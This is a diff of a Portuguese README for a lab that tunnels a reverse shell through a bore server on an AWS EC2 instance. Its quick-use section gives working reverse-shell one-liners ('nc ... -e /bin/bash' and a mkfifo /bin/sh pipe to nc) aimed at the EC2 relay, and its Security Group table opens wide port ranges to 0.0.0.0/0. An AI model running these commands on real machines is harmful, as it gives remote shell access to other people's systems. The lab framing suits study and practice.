@@ -21,7 +21,6 @@ máquina remota → EC2:<PORTA_BORE> → bore server → bore client (máquina l
 
 ## 📁 Estrutura
 
-- 📄 `docs/` — passo a passo completo do laboratório
 - 🛠️ `scripts/` — scripts de apoio (instalação, servidor, conexão reversa via FIFO)
 
 ---
@@ -36,23 +35,48 @@ máquina remota → EC2:<PORTA_BORE> → bore server → bore client (máquina l
 
 ---
 
-## 🚀 Uso rápido (comandos testados)
+## 1️⃣ Instalação do bore na EC2
 
-### 1️⃣ Na EC2
+```bash
+uname -m
+# baixar o binário correspondente à arquitetura e mover para /usr/local/bin
+```
+
+Instalar `nc` (opcional, para testes locais):
+```bash
+dnf install -y nmap-ncat
+```
+## 2️⃣ Rede na AWS
+
+Security Group (entrada):
+
+| Tipo              | Protocolo | Porta      | Origem    |
+| ----------------- | --------- | ---------- | --------- |
+| SSH               | TCP       | 22         | 0.0.0.0/0 |
+| TCP personalizado | TCP       | 7835       | 0.0.0.0/0 |
+| TCP personalizado | TCP       | 1024-65535 | 0.0.0.0/0 |
+- Network ACL: padrão da VPC.
+- Tabela de rotas: `0.0.0.0/0` → Internet Gateway.
+- Sub-rede pública com atribuição automática de IP público.
+- Salvar as regras do Security Group.
+
+## 3️⃣ Uso rápido
+
+###  Na EC2
 
 ```bash
 nohup bore server > bore.log 2>&1 &
 ss -tlnp | grep 7835
 ```
 
-### 2️⃣ Na máquina local
+###  Na máquina local
 
 ```bash
 nc -lvnp 4444
 bore local 4444 --to <IP_PUBLICO_EC2>
 ```
 
-### 3️⃣ Na máquina remota de teste
+###  Na máquina remota de teste
 
 ```bash
 nc <IP_PUBLICO_EC2> <PORTA_BORE> -e /bin/bash
@@ -63,6 +87,24 @@ Ou, se o `nc` não tiver `-e`:
 ```bash
 rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <IP_PUBLICO_EC2> <PORTA_BORE> > /tmp/f
 ```
-
 ---
+
+##📚 Referências
+🚇 bore (GitHub): https://github.com/ekzhang/bore
+
+🚇 bore — releases (binários): https://github.com/ekzhang/bore/releases
+
+☁️ Amazon EC2 — Documentação: https://docs.aws.amazon.com/ec2/
+
+🔐 Security Groups (EC2): https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html
+
+🌐 Network ACLs (VPC): https://docs.aws.amazon.com/vpc/latest/userguide/vpc-network-acls.html
+
+🗺️ Tabelas de rotas (VPC): https://docs.aws.amazon.com/vpc/latest/userguide/VPC_Route_Tables.html
+
+🧭 Internet Gateway (VPC): https://docs.aws.amazon.com/vpc/latest/userguide/VPC_Internet_Gateway.html
+
+📡 IMDSv2 — Instance Metadata Service: https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/configuring-instance-metadata-service.html
+
+🔌 nmap-ncat (Amazon Linux): https://docs.aws.amazon.com/linux/al2023/ug/
 
